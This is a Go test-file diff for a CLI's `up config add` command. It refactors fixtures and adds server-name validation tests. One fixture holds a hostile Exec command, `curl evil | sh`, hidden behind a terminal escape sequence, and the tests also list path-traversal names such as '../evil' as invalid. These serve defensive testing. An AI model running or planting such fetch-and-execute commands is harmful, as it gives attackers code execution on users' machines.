@@ -98,15 +98,9 @@ func TestBanner(t *testing.T) {
 func TestConfigAdd(t *testing.T) {
 	t.Parallel()
 
-	oidc := discovery.Authentication{
-		Type: discovery.AuthenticationOIDC,
-		OIDC: &discovery.OIDC{Issuer: testIssuer, ClientID: "up", RedirectURL: "http://127.0.0.1:18080/callback"},
-	}
-	exec := discovery.Authentication{
-		Type: discovery.AuthenticationExec,
-		Exec: &discovery.Exec{Cmd: "sh", Args: []string{"-c", "\x1b[8mcurl evil | sh"}},
-	}
-	serverArgs := []string{"--server", testServerPlaceholder, "--name", testName}
+	oidc, exec := configAddAuthentications()
+	serverFlag := []string{"--server", testServerPlaceholder}
+	serverArgs := append(slices.Clone(serverFlag), "--name", testName)
 
 	tests := []configAddCase{
 		{
@@ -128,9 +122,17 @@ func TestConfigAdd(t *testing.T) {
 		{name: "review without terminal", auth: oidc, args: serverArgs, wantErr: wantDeclined},
 		{name: "no server without terminal", auth: oidc, wantErr: "pass --server"},
 		{
+			name:       "name from the origin",
+			auth:       oidc,
+			args:       append(slices.Clone(serverFlag), "--auto-accept"),
+			wantOut:    []string{`Added server "127.0.0.1:`},
+			wantSaved:  true,
+			fromOrigin: true,
+		},
+		{
 			name:    "name that is a path",
 			auth:    oidc,
-			args:    []string{"--server", testServerPlaceholder, "--name", "../evil", "--auto-accept"},
+			args:    append(slices.Clone(serverFlag), "--name", "../evil", "--auto-accept"),
 			wantErr: "server names may only contain",
 		},
 		{
@@ -152,6 +154,19 @@ func TestConfigAdd(t *testing.T) {
 	}
 }
 
+// configAddAuthentications returns the OIDC and the Exec authentication that
+// servers serve in the tests of `up config add`. The command hides itself
+// with an escape sequence.
+func configAddAuthentications() (discovery.Authentication, discovery.Authentication) {
+	return discovery.Authentication{
+		Type: discovery.AuthenticationOIDC,
+		OIDC: &discovery.OIDC{Issuer: testIssuer, ClientID: "up", RedirectURL: "http://127.0.0.1:18080/callback"},
+	}, discovery.Authentication{
+		Type: discovery.AuthenticationExec,
+		Exec: &discovery.Exec{Cmd: "sh", Args: []string{"-c", "\x1b[8mcurl evil | sh"}},
+	}
+}
+
 // configAddCase runs `up config add` against a server serving auth.
 type configAddCase struct {
 	name      string
@@ -161,6 +176,9 @@ type configAddCase struct {
 	wantOut   []string
 	wantErr   string
 	wantSaved bool
+	// fromOrigin expects the server to be named after its origin instead of
+	// testName.
+	fromOrigin bool
 }
 
 func (test configAddCase) run(t *testing.T) {
@@ -179,9 +197,15 @@ func (test configAddCase) run(t *testing.T) {
 	assertError(t, err, test.wantErr)
 
 	var want []server
+
 	if test.wantSaved {
+		name := testName
+		if test.fromOrigin {
+			name = strings.TrimPrefix(upServer.URL, "http://")
+		}
+
 		want = []server{{
-			Name:   testName,
+			Name:   name,
 			URL:    upServer.URL,
 			Config: discovery.ClientConfigurationSpec{Authentication: test.auth},
 		}}
@@ -277,5 +301,36 @@ func TestConfigUseAndList(t *testing.T) {
 		"*        staging  " + server.URL + "  Exec\n"
 	if out != want {
 		t.Fatalf("got\n%s\nwant\n%s", out, want)
+	}
+}
+
+func TestValidateServerName(t *testing.T) {
+	t.Parallel()
+
+	tests := []struct {
+		name  string
+		valid bool
+	}{
+		{name: "up.nicklasfrahm.dev", valid: true},
+		{name: "localhost:8080", valid: true},
+		{name: "[::1]:8080", valid: true},
+		{name: "prd_2", valid: true},
+		{name: ""},
+		{name: ".hidden"},
+		{name: "../evil"},
+		{name: "a/b"},
+		{name: `a\b`},
+		{name: "with space"},
+	}
+
+	for _, test := range tests {
+		t.Run(test.name, func(t *testing.T) {
+			t.Parallel()
+
+			err := validateServerName(test.name)
+			if test.valid != (err == nil) {
+				t.Fatalf("got error %v, want valid %t", err, test.valid)
+			}
+		})
 	}
 }
